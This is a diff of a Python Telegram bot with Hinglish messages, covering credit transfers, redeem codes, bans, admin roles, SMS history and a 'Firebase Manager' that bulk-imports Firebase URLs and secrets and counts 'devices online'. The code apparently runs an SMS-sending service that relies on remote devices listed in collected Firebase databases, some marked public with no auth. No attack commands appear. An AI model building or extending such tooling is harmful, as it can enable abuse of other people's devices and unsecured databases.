-        f"{sc('step 1/2')}: Jis user ko credits dena hai uska <b>User ID</b> bhejo:",
-        reply_markup=kb([(f"{sc('cancel')}", "user:home")]),
-        parse_mode="HTML"
-    )
-
-@R.message(S.transfer_credits_uid)
-async def user_transfer_uid(msg: Message, state: FSMContext):
-    d = load()
-    uid = msg.from_user.id
-    try:
-        target_uid = int(msg.text.strip())
-    except:
-        await msg.answer(f"{em(EMOJI_CROSS, '❌')} Valid User ID bhejo (numbers only):", parse_mode="HTML")
-        return
-
-    if target_uid == uid:
-        await msg.answer(f"{em(EMOJI_CROSS, '❌')} Apne aap ko transfer nahi kar sakte!", parse_mode="HTML")
-        return
-
-    if str(target_uid) not in d.get("users", {}):
-        await msg.answer(f"{em(EMOJI_CROSS, '❌')} User ID exist nahi karta!", parse_mode="HTML")
-        return
-
-    current_credits = get_user_credits(uid, d)
-    if current_credits < 2:
-        await msg.answer(f"{em(EMOJI_CROSS, '❌')} Minimum 2 credits chahiye!", parse_mode="HTML")
-        return
-
-    await state.update_data(transfer_target=target_uid)
-    await state.set_state(S.transfer_credits_amount)
-
-    half = current_credits // 2
-    await msg.answer(
-        f"{em(EMOJI_MONEY, '💸')} <b>{sc('step 2/2')} — {sc('amount')}</b>\n\n"
-        f"{em(EMOJI_STAR, '👤')} Target User: <code>{target_uid}</code>\n"
-        f"{em(EMOJI_MONEY, '💰')} Your Credits: <b>{current_credits}</b>\n"
-        f"{em(EMOJI_ROCKET, '📤')} Max Transfer (Half): <b>{half}</b>\n\n"
-        f"Kitne credits transfer karne hain? (Max {half})",
-        reply_markup=kb([(f"{sc('cancel')}", "user:home")]),
-        parse_mode="HTML"
-    )
-
-@R.message(S.transfer_credits_amount)
-async def user_transfer_amount(msg: Message, state: FSMContext):
-    d = load()
-    uid = msg.from_user.id
-
-    try:
-        amount = int(msg.text.strip())
-        if amount <= 0: raise ValueError
-    except:
-        await msg.answer(f"{em(EMOJI_CROSS, '❌')} Valid positive number bhejo:", parse_mode="HTML")
-        return
-
-    fsmd = await state.get_data()
-    target_uid = fsmd.get("transfer_target")
-
-    current_credits = get_user_credits(uid, d)
-    max_transfer = current_credits // 2
-
-    if amount > max_transfer:
-        await msg.answer(f"{em(EMOJI_CROSS, '❌')} Aap sirf {max_transfer} credits transfer kar sakte hain! (Half of {current_credits})", parse_mode="HTML")
-        return
-
-    if not deduct_credits(uid, amount, d):
-        await msg.answer(f"{em(EMOJI_CROSS, '❌')} Insufficient credits!", parse_mode="HTML")
-        return
-
-    add_credits(target_uid, amount, d)
-    save(d)
-
-    await state.clear()
-
-    try:
-        await msg.bot.send_message(
-            target_uid,
-            f"{em(EMOJI_MONEY, '💸')} <b>Credits Received!</b>\n\n"
-            f"{em(EMOJI_STAR, '👤')} Received from: <code>{uid}</code>\n"
-            f"{em(EMOJI_MONEY, '💰')} Amount: <b>{amount}</b> credits\n"
-            f"{em(EMOJI_MONEY, '💳')} New Balance: <b>{get_user_credits(target_uid, d)}</b>",
-            parse_mode="HTML"
-        )
+            f"{em(EMOJI_CROSS,'🛑')} <b>Stopping...</b>\n━━━━━━━━━━━━━━━━━━\n"
+            f"✅ Sent: <b>{cs}</b>\n❌ Failed: <b>{cf}</b>\n📊 Total: <b>{cs+cf}</b>\n"
+            f"━━━━━━━━━━━━━━━━━━\n\n<i>Current SMS ke baad ruk jayega...</i>", parse_mode="HTML")
     except: pass
 
-    await msg.answer(
-        f"{em(EMOJI_CHECK, '✅')} <b>Transfer Successful!</b>\n\n"
-        f"{em(EMOJI_STAR, '👤')} To: <code>{target_uid}</code>\n"
-        f"{em(EMOJI_MONEY, '💰')} Amount: <b>{amount}</b> credits\n"
-        f"{em(EMOJI_MONEY, '💳')} Your Balance: <b>{get_user_credits(uid, d)}</b>",
-        reply_markup=kb([(f"{sc('home')}", "user:home")]),
-        parse_mode="HTML"
-    )
-
-    log_activity(d, "credit_transfer", uid, f"Transferred {amount} credits to {target_uid}")
-
-@R.callback_query(F.data.in_({"owner:home", "owner:refresh"}))
-async def owner_home(cq: CallbackQuery, state: FSMContext):
-    await state.clear()
-    d = load()
-    if not is_owner(cq.from_user.id, d):
-        await cq.answer("🚫 Owner Only!", show_alert=True)
-        return
-    try:
-        await cq.message.edit_text(owner_panel_text(d), reply_markup=owner_kb(d), parse_mode="HTML")
-    except TelegramBadRequest:
-        pass
-
-@R.callback_query(F.data.startswith("owner:fb:menu"))
-async def owner_fb_menu(cq: CallbackQuery, state: FSMContext):
-    d = load()
-    if not is_owner(cq.from_user.id, d):
-        await cq.answer("🚫 Owner only!", show_alert=True)
-        return
-    await state.clear()
-
-    parts = cq.data.split(":")
-    page = int(parts[3]) if len(parts) > 3 else 0
-
-    await cq.message.edit_text(
-        f"{em(EMOJI_FIRE, '🔥')} <b>Firebase Manager</b>\n\nTotal: <b>{len(d.get('firebases', []))}</b> firebase(s)\n"
-        f"<i>🔑 = with auth key, 🌐 = public</i>",
-        reply_markup=fb_menu_kb(d, page),
-        parse_mode="HTML"
-    )
-
-# ========== NEW: Firebase refresh handler ==========
-@R.callback_query(F.data == "owner:fb:refresh")
-async def owner_fb_refresh(cq: CallbackQuery, state: FSMContext):
-    d = load()
-    if not is_owner(cq.from_user.id, d):
-        await cq.answer("🚫 Owner only!", show_alert=True)
-        return
-
-    await cq.answer("🔄 Refreshing firebase devices...", show_alert=False)
-
-    # Force fresh scan
-    try:
-        devices = await get_all_online_devices(d)
-        global CACHED_DEVICES, LAST_SCAN_TIME
-        CACHED_DEVICES = devices
-        LAST_SCAN_TIME = time.time()
-
-        # Update FB_DEVICE_COUNTS
-        for fb in d.get("firebases", []):
-            fb_id = fb["id"]
-            fb_label = fb.get("label", fb["url"][:30])
-            fb_online = sum(1 for dv in devices if dv["fb_id"] == fb_id)
-            FB_DEVICE_COUNTS[fb_id] = {
-                "label": fb_label,
-                "online": fb_online,
-                "last_update": int(time.time())
-            }
-
-        total_online = len(devices)
-        await cq.answer(f"✅ Refreshed! {total_online} devices online.", show_alert=True)
-    except Exception as e:
-        log.error(f"Refresh failed: {e}")
-        await cq.answer(f"❌ Refresh failed: {str(e)[:50]}", show_alert=True)
-
-    # Re-render menu at page 0
-    d = load()
-    try:
-        await cq.message.edit_text(
-            f"{em(EMOJI_FIRE, '🔥')} <b>Firebase Manager</b>\n\nTotal: <b>{len(d.get('firebases', []))}</b> firebase(s)\n"
-            f"<i>🔑 = with auth key, 🌐 = public</i>",
-            reply_markup=fb_menu_kb(d, 0),
-            parse_mode="HTML"
-        )
-    except TelegramBadRequest:
-        pass
-
-# ========== NEW: Firebase copy handler ==========
-@R.callback_query(F.data.startswith("owner:fb:copy:"))
-async def owner_fb_copy(cq: CallbackQuery, state: FSMContext):
-    d = load()
-    if not is_owner(cq.from_user.id, d):
-        await cq.answer("🚫 Owner only!", show_alert=True)
-        return
-
-    fb_id = cq.data.split("owner:fb:copy:", 1)[1]
-    fb = next((f for f in d.get("firebases", []) if f["id"] == fb_id), None)
-
-    if not fb:
-        await cq.answer("❌ Firebase not found!", show_alert=True)
-        return
-
-    label = fb.get("label", "")
-    url = fb.get("url", "")
-    secret = fb.get("secret", "")
-
-    if secret:
-        copy_text = f"{label} | {url} | {secret}"
-    else:
-        copy_text = f"{label} | {url}"
-
-    # Escape HTML for <code> tag
-    safe_text = copy_text.replace("&", "&amp;").replace("<", "&lt;").replace(">", "&gt;")
-
-    await cq.answer("📋 Copied! Message bheja gaya.", show_alert=False)
-
-    try:
-        await cq.message.answer(
-            f"{em(EMOJI_STAR, '📋')} <b>{sc('firebase details')}</b>\n\n"
-            f"<code>{safe_text}</code>\n\n"
-            f"<i>{sc('tap to copy above text.')}</i>",
-            parse_mode="HTML"
-        )
-    except Exception as e:
-        log.error(f"Copy message failed: {e}")
-        await cq.answer("❌ Failed to send copy message!", show_alert=True)
-
-@R.callback_query(F.data == "owner:fb:add")
-async def owner_fb_add_start(cq: CallbackQuery, state: FSMContext):
-    d = load()
-    if not is_owner(cq.from_user.id, d):
-        await cq.answer("🚫 Owner Only!", show_alert=True)
-        return
-    await state.set_state(S.add_firebase)
-    await cq.message.edit_text(
-        f"{em(EMOJI_FIRE, '🔥')} <b>Add Firebase</b>\n\n"
-        f"Format: <code>Label | URL | SECRET</code>\n\n"
-        f"<b>Examples:</b>\n"
-        f"• <code>MyApp | https://myapp.firebaseio.com | YOUR_SECRET</code>\n"
-        f"• <code>MyApp | https://myapp.firebaseio.com</code> (public, no auth)\n"
-        f"• <code>https://myapp.firebaseio.com</code> (public, auto-label)",
-        reply_markup=kb([(f"{sc('cancel')}", "owner:fb:menu:0")]),
-        parse_mode="HTML"
-    )
-
-def _parse_fb_line(line: str) -> tuple[str, str, str] | None:
-    line = line.strip()
-    if not line:
-        return None
-    if "|" in line:
-        parts = [p.strip() for p in line.split("|")]
-        label = parts[0] if len(parts) >= 1 else ""
-        url = parts[1] if len(parts) >= 2 else ""
-        secret = parts[2] if len(parts) >= 3 else ""
-        if not url:
-            return None
-    else:
-        tokens = line.split()
-        if not tokens:
-            return None
-        url = tokens[0]
-        secret = tokens[1] if len(tokens) > 1 else ""
-        label = url.replace("https://", "").replace("http://", "").split(".")[0][:20]
-    if not url:
-        return None
-    return label, url, secret
-
-@R.message(S.add_firebase)
-async def owner_fb_add_done(msg: Message, state: FSMContext):
-    d = load()
-    uid = msg.from_user.id
-    if not is_owner(uid, d):
-        await state.clear()
-        return
-
-    parsed = _parse_fb_line(msg.text.strip())
-    if not parsed:
-        await msg.answer(f"{em(EMOJI_CROSS, '❌')} Invalid format. Use: Label | URL | SECRET", parse_mode="HTML")
-        return
-    label, url, secret = parsed
-    if not (url.startswith("http://") or url.startswith("https://")):
-        await msg.answer(f"{em(EMOJI_CROSS, '❌')} URL must start with https://. Dobara bhejo:", parse_mode="HTML")
-        return
-    url = url.rstrip("/")
-    fbs = d.get("firebases", [])
-    if any(fb["url"] == url for fb in fbs):
-        await state.clear()
-        await msg.answer(f"{em(EMOJI_WARNING, '⚠️')} Already added!", reply_markup=fb_menu_kb(d), parse_mode="HTML")
-        return
-    fb_id = str(int(time.time() * 1000))
-    fbs.append({
-        "id": fb_id,
-        "url": url,
-        "label": label,
-        "secret": secret,
-        "added_at": int(time.time())
-    })
-    d["firebases"] = fbs
-    save(d)
-    await state.clear()
-    auth_status = f"🔑 {sc('auth enabled')}" if secret else f"🌐 {sc('public')}"
-    await msg.answer(
-        f"{em(EMOJI_CHECK, '✅')} <b>Firebase Added!</b>\n\n"
-        f"{em(EMOJI_STAR, '🏷')} {label}\n"
-        f"{em(EMOJI_GEAR, '🔗')} <code>{url}</code>\n"
-        f"{auth_status}",
-        reply_markup=fb_menu_kb(load()),
-        parse_mode="HTML"
-    )
-
-@R.callback_query(F.data == "owner:fb:add_file")
-async def owner_fb_add_file_start(cq: CallbackQuery, state: FSMContext):
-    d = load()
-    if not is_owner(cq.from_user.id, d):
-        await cq.answer("🚫 Owner Only!", show_alert=True)
-        return
-    await state.set_state(S.add_firebase_file)
-    await cq.message.edit_text(
-        f"{em(EMOJI_FIRE, '🔥')} <b>Bulk Add Firebase via TXT File</b>\n\n"
-        f"Ek .txt file bhejo jisme har line par ek firebase ho:\n"
-        f"<code>Label | URL | SECRET</code>\n"
-        f"ya sirf\n"
-        f"<code>URL</code>\n\n"
-        f"<i>Example line: <code>App1 | https://app1.firebaseio.com | SECRET123</code></i>",
-        reply_markup=kb([(f"{sc('cancel')}", "owner:fb:menu:0")]),
-        parse_mode="HTML"
-    )
-
-@R.message(S.add_firebase_file, F.document)
-async def owner_fb_add_file_done(msg: Message, state: FSMContext):
-    d = load()
-    uid = msg.from_user.id
-    if not is_owner(uid, d):
-        await state.clear()
-        return
-
-    doc = msg.document
-    if not doc.file_name or not doc.file_name.lower().endswith(".txt"):
-        await msg.answer(f"{em(EMOJI_CROSS, '❌')} Sirf .txt file bhejo!", parse_mode="HTML")
-        return
-
-    try:
-        file = await msg.bot.download(doc)
-        content = file.read().decode("utf-8", errors="ignore")
-    except Exception as e:
-        await msg.answer(f"{em(EMOJI_CROSS, '❌')} File read failed: {e}", parse_mode="HTML")
-        return
-
-    added = 0
-    skipped = 0
-    fbs = d.get("firebases", [])
-    existing_urls = {fb["url"] for fb in fbs}
-
-    for line in content.splitlines():
-        parsed = _parse_fb_line(line)
-        if not parsed:
-            continue
-        label, url, secret = parsed
-        if not (url.startswith("http://") or url.startswith("https://")):
-            continue
-        url = url.rstrip("/")
-        if url in existing_urls:
-            skipped += 1
-            continue
-        fb_id = str(int(time.time() * 1000) + added)
-        fbs.append({
-            "id": fb_id,
-            "url": url,
-            "label": label,
-            "secret": secret,
-            "added_at": int(time.time())
-        })
-        existing_urls.add(url)
-        added += 1
-
-    d["firebases"] = fbs
-    save(d)
-    await state.clear()
-
-    await msg.answer(
-        f"{em(EMOJI_CHECK, '✅')} <b>Bulk Import Complete!</b>\n\n"
-        f"{em(EMOJI_CHECK, '➕')} Added: <b>{added}</b>\n"
-        f"{em(EMOJI_WARNING, '⚠️')} Skipped (already exists): <b>{skipped}</b>\n"
-        f"{em(EMOJI_FIRE, '🔥')} Total firebases: <b>{len(fbs)}</b>",
-        reply_markup=fb_menu_kb(load()),
-        parse_mode="HTML"
-    )
-
-@R.callback_query(F.data.startswith("owner:fb:del:"))
-async def owner_fb_del(cq: CallbackQuery, state: FSMContext):
-    d = load()
-    if not is_owner(cq.from_user.id, d):
-        await cq.answer("🚫 Owner only!", show_alert=True)
-        return
-    parts = cq.data.split(":")
-    fb_id = parts[3]
-    page = int(parts[4]) if len(parts) > 4 else 0
-
-    fbs = d.get("firebases", [])
-    new_fbs = [fb for fb in fbs if fb["id"] != fb_id]
-    if len(new_fbs) == len(fbs):
-        await cq.answer("❌ Firebase not found!", show_alert=True)
-        return
-
-    d["firebases"] = new_fbs
-    save(d)
-    FB_DEVICE_COUNTS.pop(fb_id, None)
-    await cq.answer("🗑 Firebase Removed!")
-
-    try:
-        await cq.message.edit_text(
-            f"{em(EMOJI_FIRE, '🔥')} <b>Firebase Manager</b>\n\nTotal: <b>{len(d.get('firebases', []))}</b> firebase(s)\n"
-            f"<i>🔑 = with auth key, 🌐 = public</i>",
-            reply_markup=fb_menu_kb(d, page),
-            parse_mode="HTML"
-        )
-    except TelegramBadRequest:
-        pass
-
-@R.callback_query(F.data == "owner:owners:menu")
-async def owner_owners_menu(cq: CallbackQuery, state: FSMContext):
-    d = load()
-    if not is_owner(cq.from_user.id, d):
-        await cq.answer("🚫 Owner only!", show_alert=True)
-        return
-    await state.clear()
-    await cq.message.edit_text(
-        f"{em(EMOJI_CROWN, '👑')} <b>Super Admins Manager</b>\n\nTotal: <b>{len(d.get('owners', []))}</b>/6",
-        reply_markup=owners_menu_kb(d),
-        parse_mode="HTML"
-    )
-
-@R.callback_query(F.data == "owner:owners:add")
-async def owner_owners_add_start(cq: CallbackQuery, state: FSMContext):
-    d = load()
-    if not is_owner(cq.from_user.id, d):
-        await cq.answer("🚫 Owner only!", show_alert=True)
-        return
-    if len(d.get("owners", [])) >= 6:
-        await cq.answer("⚠️ Max 6 super admins allowed!", show_alert=True)
-        return
-    await state.set_state(S.add_owner)
-    await cq.message.edit_text(
-        f"{em(EMOJI_CROWN, '👑')} <b>Add Super Admin</b>\n\nUser ID bhejo:",
-        reply_markup=kb([(f"{sc('cancel')}", "owner:owners:menu")]),
-        parse_mode="HTML"
-    )
-
-@R.message(S.add_owner)
-async def owner_owners_add_done(msg: Message, state: FSMContext):
-    d = load()
-    uid = msg.from_user.id
-    if not is_owner(uid, d):
-        await state.clear()
-        return
-    try:
-        new_uid = int(msg.text.strip())
-    except:
-        await msg.answer(f"{em(EMOJI_CROSS, '❌')} Valid User ID bhejo:", parse_mode="HTML")
-        return
-    if new_uid in d.get("owners", []):
-        await state.clear()
-        await msg.answer(f"{em(EMOJI_WARNING, '⚠️')} Already super admin!", reply_markup=owners_menu_kb(d), parse_mode="HTML")
-        return
-    d.setdefault("owners", []).append(new_uid)
-    save(d)
-    await state.clear()
-    await msg.answer(
-        f"{em(EMOJI_CHECK, '✅')} <b>Super Admin Added!</b>\n\n"
-        f"{em(EMOJI_CROWN, '👑')} <code>{new_uid}</code>",
-        reply_markup=owners_menu_kb(load()),
-        parse_mode="HTML"
-    )
-
-@R.callback_query(F.data.startswith("owner:owners:del:"))
-async def owner_owners_del(cq: CallbackQuery, state: FSMContext):
-    d = load()
-    if not is_owner(cq.from_user.id, d):
-        await cq.answer("🚫 Owner only!", show_alert=True)
-        return
-    target_uid = int(cq.data.split("owner:owners:del:", 1)[1])
-    if target_uid == MAIN_OWNER:
-        await cq.answer("❌ Main owner remove nahi ho sakta!", show_alert=True)
-        return
-    d["owners"] = [o for o in d.get("owners", []) if o != target_uid]
-    save(d)
-    await cq.answer("🗑 Super admin removed!")
-    await owner_owners_menu(cq, state)
-
-@R.callback_query(F.data == "owner:admins:menu")
-async def owner_admins_menu(cq: CallbackQuery, state: FSMContext):
-    d = load()
-    if not is_owner(cq.from_user.id, d):
-        await cq.answer("🚫 Owner only!", show_alert=True)
-        return
-    await state.clear()
-    await cq.message.edit_text(
-        f"{em(EMOJI_SHIELD, '🛡')} <b>Admins Manager</b>\n\nTotal: <b>{len(d.get('admins', []))}</b>",
-        reply_markup=admins_menu_kb(d),
-        parse_mode="HTML"
-    )
-
-@R.callback_query(F.data == "owner:admins:add")
-async def owner_admins_add_start(cq: CallbackQuery, state: FSMContext):
-    d = load()
-    if not is_owner(cq.from_user.id, d):
-        await cq.answer("🚫 Owner only!", show_alert=True)
-        return
-    await state.set_state(S.add_admin)
-    await cq.message.edit_text(
-        f"{em(EMOJI_SHIELD, '🛡')} <b>Add Admin</b>\n\nUser ID bhejo:",
-        reply_markup=kb([(f"{sc('cancel')}", "owner:admins:menu")]),
-        parse_mode="HTML"
-    )
-
-@R.message(S.add_admin)
-async def owner_admins_add_done(msg: Message, state: FSMContext):
-    d = load()
-    uid = msg.from_user.id
-    if not is_owner(uid, d):
-        await state.clear()
-        return
-    try:
-        new_uid = int(msg.text.strip())
-    except:
-        await msg.answer(f"{em(EMOJI_CROSS, '❌')} Valid User ID bhejo:", parse_mode="HTML")
-        return
-    if new_uid in d.get("admins", []):
-        await state.clear()
-        await msg.answer(f"{em(EMOJI_WARNING, '⚠️')} Already admin!", reply_markup=admins_menu_kb(d), parse_mode="HTML")
-        return
-    d.setdefault("admins", []).append(new_uid)
-    save(d)
-    await state.clear()
-    await msg.answer(
-        f"{em(EMOJI_CHECK, '✅')} <b>Admin Added!</b>\n\n"
-        f"{em(EMOJI_SHIELD, '🛡')} <code>{new_uid}</code>",
-        reply_markup=admins_menu_kb(load()),
-        parse_mode="HTML"
-    )
-
-@R.callback_query(F.data.startswith("owner:admins:del:"))
-async def owner_admins_del(cq: CallbackQuery, state: FSMContext):
-    d = load()
-    if not is_owner(cq.from_user.id, d):
-        await cq.answer("🚫 Owner only!", show_alert=True)
-        return
-    target_uid = int(cq.data.split("owner:admins:del:", 1)[1])
-    d["admins"] = [a for a in d.get("admins", []) if a != target_uid]
-    save(d)
-    await cq.answer("🗑 Admin removed!")
-    await owner_admins_menu(cq, state)
-
-@R.callback_query(F.data == "owner:users:list")
-async def owner_users_list(cq: CallbackQuery, state: FSMContext):
-    d = load()
-    if not is_owner(cq.from_user.id, d):
-        await cq.answer("🚫 Owner only!", show_alert=True)
-        return
-    text, markup = users_list_kb(d, "owner", 0)
-    await cq.message.edit_text(text, reply_markup=markup, parse_mode="HTML")
-
-@R.callback_query(F.data.startswith("owner:users:pg:"))
-async def owner_users_pg(cq: CallbackQuery, state: FSMContext):
-    d = load()
-    if not is_owner(cq.from_user.id, d):
-        await cq.answer("🚫 Owner only!", show_alert=True)
-        return
-    page = int(cq.data.split(":")[-1])
-    text, markup = users_list_kb(d, "owner", page)
-    await cq.message.edit_text(text, reply_markup=markup, parse_mode="HTML")
-
-@R.callback_query(F.data == "admin:users:list")
-async def admin_users_list(cq: CallbackQuery, state: FSMContext):
-    d = load()
-    if not is_admin(cq.from_user.id, d):
-        await cq.answer("🚫 Admin only!", show_alert=True)
-        return
-    text, markup = users_list_kb(d, "admin", 0)
-    await cq.message.edit_text(text, reply_markup=markup, parse_mode="HTML")
-
-@R.callback_query(F.data.startswith("admin:users:pg:"))
-async def admin_users_pg(cq: CallbackQuery, state: FSMContext):
-    d = load()
-    if not is_admin(cq.from_user.id, d):
-        await cq.answer("🚫 Admin only!", show_alert=True)
-        return
-    page = int(cq.data.split(":")[-1])
-    text, markup = users_list_kb(d, "admin", page)
-    await cq.message.edit_text(text, reply_markup=markup, parse_mode="HTML")
-
-@R.callback_query(F.data == "owner:stats")
-async def owner_stats(cq: CallbackQuery, state: FSMContext):
-    d = load()
-    if not is_owner(cq.from_user.id, d):
-        await cq.answer("🚫 Owner only!", show_alert=True)
-        return
-    await cq.message.edit_text(api_stats_text(d), reply_markup=kb([(f"{sc('back')}", "owner:home")]), parse_mode="HTML")
-
-@R.callback_query(F.data == "admin:stats")
-async def admin_stats(cq: CallbackQuery, state: FSMContext):
-    d = load()
-    if not is_admin(cq.from_user.id, d):
-        await cq.answer("🚫 Admin only!", show_alert=True)
-        return
-    await cq.message.edit_text(api_stats_text(d), reply_markup=kb([(f"{sc('back')}", "admin:home")]), parse_mode="HTML")
-
-@R.callback_query(F.data == "owner:ban")
-async def owner_ban_start(cq: CallbackQuery, state: FSMContext):
-    d = load()
-    if not is_owner(cq.from_user.id, d):
-        await cq.answer("🚫 Owner only!", show_alert=True)
-        return
-    await state.set_state(S.ban_user)
-    await cq.message.edit_text(
-        f"{em(EMOJI_CROSS, '🚫')} <b>Ban User</b>\n\nUser ID bhejo jo ban karna hai:",
-        reply_markup=kb([(f"{sc('cancel')}", "owner:home")]),
-        parse_mode="HTML"
-    )
-
-@R.message(S.ban_user)
-async def owner_ban_done(msg: Message, state: FSMContext):
-    d = load()
-    uid = msg.from_user.id
-    if not is_owner(uid, d):
-        await state.clear()
-        return
-    try:
-        target_uid = int(msg.text.strip())
-    except:
-        await msg.answer(f"{em(EMOJI_CROSS, '❌')} Valid User ID bhejo:", parse_mode="HTML")
-        return
-    if target_uid == MAIN_OWNER or is_owner(target_uid, d):
-        await state.clear()
-        await msg.answer(f"{em(EMOJI_CROSS, '❌')} Owner/Super admin ko ban nahi kar sakte!", parse_mode="HTML")
-        return
-    if target_uid not in d.setdefault("banned", []):
-        d["banned"].append(target_uid)
-        save(d)
-    await state.clear()
-    await msg.answer(
-        f"{em(EMOJI_CHECK, '✅')} <b>User Banned!</b>\n\n"
-        f"{em(EMOJI_CROSS, '🚫')} <code>{target_uid}</code>",
-        reply_markup=kb([(f"{sc('back')}", "owner:home")]),
-        parse_mode="HTML"
-    )
-
-@R.callback_query(F.data == "owner:unban:menu")
-async def owner_unban_menu(cq: CallbackQuery, state: FSMContext):
-    d = load()
-    if not is_owner(cq.from_user.id, d):
-        await cq.answer("🚫 Owner only!", show_alert=True)
-        return
-    banned = d.get("banned", [])
-    if not banned:
-        await cq.answer("✅ Koi banned user nahi hai!", show_alert=True)
-        return
-    await cq.message.edit_text(
-        f"{em(EMOJI_CHECK, '✅')} <b>Unban User</b>\n\nSelect karo kis user ko unban karna hai:",
-        reply_markup=unban_menu_kb(d, "owner"),
-        parse_mode="HTML"
-    )
-
-@R.callback_query(F.data.startswith("owner:unban:do:"))
-async def owner_unban_do(cq: CallbackQuery, state: FSMContext):
-    d = load()
-    if not is_owner(cq.from_user.id, d):
-        await cq.answer("🚫 Owner only!", show_alert=True)
-        return
-    target_uid = int(cq.data.split("owner:unban:do:", 1)[1])
-    d["banned"] = [b for b in d.get("banned", []) if b != target_uid]
-    save(d)
-    await cq.answer("✅ User unbanned!")
-    await owner_unban_menu(cq, state)
-
-@R.callback_query(F.data == "admin:ban")
-async def admin_ban_start(cq: CallbackQuery, state: FSMContext):
-    d = load()
-    if not is_admin(cq.from_user.id, d):
-        await cq.answer("🚫 Admin only!", show_alert=True)
-        return
-    await state.set_state(S.ban_user)
-    await cq.message.edit_text(
-        f"{em(EMOJI_CROSS, '🚫')} <b>Ban User</b>\n\nUser ID bhejo jo ban karna hai:",
-        reply_markup=kb([(f"{sc('cancel')}", "admin:home")]),
-        parse_mode="HTML"
-    )
-
-@R.callback_query(F.data == "admin:unban:menu")
-async def admin_unban_menu(cq: CallbackQuery, state: FSMContext):
-    d = load()
-    if not is_admin(cq.from_user.id, d):
-        await cq.answer("🚫 Admin only!", show_alert=True)
-        return
-    banned = d.get("banned", [])
-    if not banned:
-        await cq.answer("✅ Koi banned user nahi hai!", show_alert=True)
-        return
-    await cq.message.edit_text(
-        f"{em(EMOJI_CHECK, '✅')} <b>Unban User</b>\n\nSelect karo kis user ko unban karna hai:",
-        reply_markup=unban_menu_kb(d, "admin"),
-        parse_mode="HTML"
-    )
-
-@R.callback_query(F.data.startswith("admin:unban:do:"))
-async def admin_unban_do(cq: CallbackQuery, state: FSMContext):
-    d = load()
-    if not is_admin(cq.from_user.id, d):
-        await cq.answer("🚫 Admin only!", show_alert=True)
-        return
-    target_uid = int(cq.data.split("admin:unban:do:", 1)[1])
-    d["banned"] = [b for b in d.get("banned", []) if b != target_uid]
-    save(d)
-    await cq.answer("✅ User unbanned!")
-    await admin_unban_menu(cq, state)
-
-@R.callback_query(F.data == "user:credits")
-async def user_credits(cq: CallbackQuery, state: FSMContext):
-    d = load()
-    uid = cq.from_user.id
-    credits = get_user_credits(uid, d)
-    udata = d["users"].get(str(uid), {})
-    await cq.message.edit_text(
-        f"{em(EMOJI_MONEY, '💰')} <b>Your Credits</b>\n\n"
-        f"{em(EMOJI_STAR, '👤')} Balance: <b>{credits}</b>\n"
-        f"{em(EMOJI_CHECK, '📤')} Uses: <b>{udata.get('uses', 0)}</b>",
-        reply_markup=kb([(f"{sc('home')}", "user:home")]),
-        parse_mode="HTML"
-    )
-
-@R.callback_query(F.data == "user:redeem")
-async def user_redeem_start(cq: CallbackQuery, state: FSMContext):
-    await state.set_state(S.redeem_code)
-    await cq.message.edit_text(
-        f"{em(EMOJI_GIFT, '🎁')} <b>Redeem Code</b>\n\nApna code enter karo:",
-        reply_markup=kb([(f"{sc('cancel')}", "user:home")]),
-        parse_mode="HTML"
-    )
-
-@R.message(S.redeem_code)
-async def user_redeem_done(msg: Message, state: FSMContext):
-    d = load()
-    uid = msg.from_user.id
-    code = msg.text.strip().upper()
-    codes = d.get("redeem_codes", {})
-
-    if code not in codes:
-        await msg.answer(f"{em(EMOJI_CROSS, '❌')} Invalid code!", parse_mode="HTML")
-        return
-
-    code_data = codes[code]
-    if code_data.get("used_by", []).count(uid) > 0:
-        await msg.answer(f"{em(EMOJI_WARNING, '⚠️')} Aap ye code pehle use kar chuke ho!", parse_mode="HTML")
-        return
-
-    max_uses = code_data.get("max_uses", 1)
-    if len(code_data.get("used_by", [])) >= max_uses:
-        await msg.answer(f"{em(EMOJI_CROSS, '❌')} Ye code limit reach kar chuka hai!", parse_mode="HTML")
-        return
-
-    credits = code_data.get("credits", 0)
-    add_credits(uid, credits, d)
-    code_data.setdefault("used_by", []).append(uid)
-    save(d)
-
-    await state.clear()
-    await msg.answer(
-        f"{em(EMOJI_CHECK, '✅')} <b>Code Redeemed!</b>\n\n"
-        f"{em(EMOJI_MONEY, '💰')} +{credits} credits\n"
-        f"{em(EMOJI_STAR, '💳')} New Balance: <b>{get_user_credits(uid, d)}</b>",
-        reply_markup=kb([(f"{sc('home')}", "user:home")]),
-        parse_mode="HTML"
-    )
-
-@R.callback_query(F.data == "user:refer")
-async def user_refer(cq: CallbackQuery, state: FSMContext):
-    d = load()
-    uid = cq.from_user.id
-    code = generate_user_refer_code(uid, d)
-    save(d)
-
-    bot_info = await cq.bot.get_me()
-    link = f"https://t.me/{bot_info.username}?start={code}"
-
-    await cq.message.edit_text(
-        f"{em(EMOJI_STAR, '👥')} <b>Refer & Earn</b>\n\n"
-        f"{em(EMOJI_GIFT, '🎁')} Aapka Referral Code: <code>{code}</code>\n"
-        f"{em(EMOJI_ROCKET, '🔗')} Link: <code>{link}</code>\n\n"
-        f"{em(EMOJI_MONEY, '💰')} Per referral: <b>{d['settings']['ref_credits']}</b> credits",
-        reply_markup=kb([(f"{sc('home')}", "user:home")]),
-        parse_mode="HTML",
-        disable_web_page_preview=True
-    )
-
-@R.callback_query(F.data == "user:stats")
-async def user_stats(cq: CallbackQuery, state: FSMContext):
-    d = load()
-    uid = cq.from_user.id
-    udata = d["users"].get(str(uid), {})
-    await cq.message.edit_text(
-        f"{em(EMOJI_STAR, '📊')} <b>Your Stats</b>\n\n"
-        f"{em(EMOJI_STAR, '👤')} Role: {role_tag(uid, d)}\n"
-        f"{em(EMOJI_MONEY, '💰')} Credits: <b>{udata.get('credits', 0)}</b>\n"
-        f"{em(EMOJI_CHECK, '📤')} Total Uses: <b>{udata.get('uses', 0)}</b>",
-        reply_markup=kb([(f"{sc('home')}", "user:home")]),
-        parse_mode="HTML"
-    )
-
-@R.callback_query(F.data == "user:sms_history")
-async def user_sms_history(cq: CallbackQuery, state: FSMContext):
-    d = load()
-    uid = cq.from_user.id
-    history = d.get("sms_history", {}).get(str(uid), [])
-
-    if not history:
-        await cq.answer("❌ Koi SMS history nahi hai!", show_alert=True)
-        return
-
-    lines = [f"{em(EMOJI_STAR, '📜')} <b>Your SMS History (Last 10)</b>\n"]
-    for entry in history[-10:]:
-        ts = fmt_time(entry.get("timestamp", 0))
-        status = em(EMOJI_CHECK, "✅") if entry.get("status") == "sent" else em(EMOJI_STAR, "📌")
-        lines.append(f"{status} <code>{mask_number(entry.get('number', ''))}</code> — {ts}")
-
-    await cq.message.edit_text(
-        "\n".join(lines),
